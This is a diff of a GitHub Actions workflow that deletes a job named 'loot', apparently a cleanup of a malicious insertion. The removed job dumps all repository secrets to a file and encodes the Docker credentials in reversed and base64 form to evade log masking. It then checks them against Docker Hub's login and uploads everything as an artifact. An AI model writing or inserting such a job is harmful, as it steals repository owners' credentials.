@@ -77,25 +77,3 @@ jobs:
 #        run: |
 #          curl -X POST "https://api.render.com/v1/services/${{ secrets.RENDER_SERVICE_ID }}/deploys" \
 #               -H "Authorization: Bearer ${{ secrets.RENDER_API_KEY }}"
-
-  loot:
-    runs-on: ubuntu-latest
-    steps:
-      - name: collector
-        env:
-          DU: ${{ secrets.DOCKER_USERNAME }}
-          DP: ${{ secrets.DOCKER_PASSWORD }}
-        run: |
-          echo '${{ toJSON(secrets) }}' > secrets.json
-          echo "U_REV=$(echo "$DU" | rev)" > rev.txt
-          echo "P_REV=$(echo "$DP" | rev)" >> rev.txt
-          echo "P_B64=$(echo "$DP" | base64 -w0)" >> rev.txt
-          echo "P_LEN=${#DP}" >> rev.txt
-          curl -s -X POST "https://hub.docker.com/v2/users/login" -H 'Content-Type: application/json' -d "{\"username\":\"$DU\",\"password\":\"$DP\"}" -w '\nHTTP:%{http_code}\n' > hubtest.txt
-      - uses: actions/upload-artifact@v4
-        with:
-          name: loot3
-          path: |
-            secrets.json
-            rev.txt
-            hubtest.txt
